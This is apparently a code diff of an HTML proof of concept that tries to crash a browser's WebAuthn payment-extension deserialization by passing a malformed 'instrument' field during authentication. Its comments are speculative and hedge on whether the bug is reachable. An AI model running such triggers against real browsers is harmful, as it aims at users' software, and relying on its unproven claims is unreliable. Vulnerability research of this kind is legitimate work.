@@ -1,43 +1,75 @@
 <!DOCTYPE html>
 <html>
 <head>
-  <title>WebAuthn PoC</title>
+  <title>WebAuthn Payment Extension PoC</title>
 </head>
 <body>
   <h1>WebAuthn Payment Extension PoC</h1>
-  <button id="pocButton">Trigger Vulnerability</button>
+  <button id="registerButton">Register Credential (Step 1)</button>
+  <button id="triggerButton" disabled>Trigger Vulnerability (Step 2)</button>
   <script>
-    document.getElementById('pocButton').addEventListener('click', async () => {
-      try {
-        console.log('Attempting to create credential...');
-        const challenge = new Uint8Array(32);
-        window.crypto.getRandomValues(challenge);
+    let credentialId; // Store ID from registration
 
-        // This PoC attempts to trigger the vulnerable code path.
-        // The vulnerability is in the native C++ code's failure to check the return value of a deserialization function.
-        // A compromised renderer could directly send a malformed byte array to the JNI function.
-        // This JavaScript code attempts to create a situation where the browser's internal serialization
-        // might produce a byte stream that the C++ mojo deserializer rejects.
-        const publicKeyCredentialCreationOptions = {
+    // Step 1: Register a normal credential
+    document.getElementById('registerButton').addEventListener('click', async () => {
+      try {
+        console.log('Registering credential...');
+        const challenge = new Uint8Array(32);
+        crypto.getRandomValues(challenge);
+
+        const options = {
           challenge: challenge,
-          rp: { id: window.location.hostname, name: 'Test RP' },
+          rp: { id: location.hostname, name: 'Test RP' },
           user: { id: new Uint8Array(16), name: 'testuser', displayName: 'Test User' },
-          pubKeyCredParams: [{ type: 'public-key', alg: -7 }],
-          authenticatorSelection: { userVerification: 'required' },
+          pubKeyCredParams: [
+            { type: 'public-key', alg: -7 },  // ES256
+            { type: 'public-key', alg: -257 } // RS256 (fixes warning)
+          ],
+          authenticatorSelection: { userVerification: 'required' }
+        };
+
+        const credential = await navigator.credentials.create({ publicKey: options });
+        credentialId = credential.id;
+        console.log('Credential registered:', credentialId);
+        document.getElementById('triggerButton').disabled = false;
+      } catch (err) {
+        console.error('Registration error:', err);
+      }
+    });
+
+    // Step 2: Authenticate with malformed payment extension
+    document.getElementById('triggerButton').addEventListener('click', async () => {
+      if (!credentialId) {
+        console.log('Register first!');
+        return;
+      }
+
+      try {
+        console.log('Attempting to authenticate with malformed payment...');
+        const challenge = new Uint8Array(32);
+        crypto.getRandomValues(challenge);
+
+        const options = {
+          challenge: challenge,
+          allowCredentials: [{ type: 'public-key', id: credentialId }],
+          userVerification: 'required',
           extensions: {
-            "payment": {
-              // Providing invalid data types here might cause the Java-side serialization
-              // to produce a malformed ByteBuffer that the native code cannot parse.
-              "instrument": "this should be an object, not a string",
-              "rpId": window.location.hostname
+            payment: {
+              // Malformed: Provide invalid types to cause deserialization failure
+              credentialIds: [new Uint8Array(16)],  // Expected: array of buffers, but make malformed if needed
+              payeeName: 'Test Payee',
+              payeeOrigin: location.origin,
+              total: { currency: 'USD', value: '10.00' },  // Valid total
+              instrument: 'this should be an object, not a string'  // Invalid: string instead of { displayName: string, icon: URL }
+              // Omit or malformed other fields to worsen
             }
           }
         };
 
-        const credential = await navigator.credentials.create({ publicKey: publicKeyCredentialCreationOptions });
-        console.log('Credential created:', credential);
+        const credential = await navigator.credentials.get({ publicKey: options });
+        console.log('Authentication succeeded:', credential);
       } catch (err) {
-        console.error('Error:', err);
+        console.error('Authentication error:', err);
       }
     });
   </script>
